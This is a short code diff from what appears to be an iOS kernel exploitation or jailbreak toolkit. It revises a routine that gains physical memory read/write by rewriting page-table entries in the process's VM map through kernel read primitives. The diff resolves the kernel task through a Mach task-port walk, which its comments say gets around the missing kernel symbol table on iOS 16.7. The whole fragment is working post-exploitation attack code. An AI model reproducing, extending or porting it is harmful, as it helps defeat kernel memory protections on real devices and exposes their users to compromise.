@@ -431,21 +431,21 @@ static int sword_physrw_pte_physaccess_mapped(uint64_t pa, uint64_t size,
     return 0;
 }
 
-static int sword_physrw_pte_handoff(int32_t pid, uint64_t *asidPtr)
+static int sword_physrw_pte_handoff(uint64_t task, uint64_t *asidPtr)
 {
-    if (!pid) {
-        return -1;
-    }
-
-    uint64_t proc = sword_proc_find(pid);
-    if (!proc) {
+    /*
+     * task is resolved without any kernel symbol: sword_physrw_pte_init
+     * obtains it via sword_task_self_via_port(), which walks the Mach task
+     * port. This bypasses the allproc symbol lookup, which returns 0 on
+     * iOS 16.7 because the kernel symtab is unmapped. Returning -2 here
+     * used to mean "proc not found"; now it means "task not resolved".
+     */
+    if (!task) {
         return -2;
     }
 
     int ret = 0;
     do {
-        uint64_t task = sword_proc_task(proc);
-        if (!task) { ret = -3; break; }
 
         uint64_t vmMap = kread_ptr(task + koffsetof(task, map));
         if (!vmMap) { ret = -4; break; }
@@ -484,12 +484,10 @@ static int sword_physrw_pte_handoff(int32_t pid, uint64_t *asidPtr)
                         PTE_NON_GLOBAL | PTE_OUTER_SHAREABLE |
                         PTE_LEVEL3_ENTRY);
 
-        if ((int32_t)getpid() == pid) {
-            sword_physrw_pte_flush_tlb();
-        }
+        // task is our own, so the TLB flush always applies.
+        sword_physrw_pte_flush_tlb();
     } while (0);
 
-    sword_proc_rele(proc);
     return ret;
 }
 
@@ -503,7 +501,11 @@ int sword_physrw_pte_init(bool received_handoff, uint64_t asid_ptr)
 
     if (!received_handoff) {
         uint64_t asid = 0;
-        int r = sword_physrw_pte_handoff((int32_t)getpid(), &asid);
+        // Resolve the kernel task address without any symbol: the Mach task
+        // port walk (sword_task_self_via_port) replaces the allproc-based
+        // proc_find, which fails on iOS 16.7 where the symtab is unmapped.
+        uint64_t task = sword_task_self_via_port();
+        int r = sword_physrw_pte_handoff(task, &asid);
         if (r != 0) {
             return r;
         }
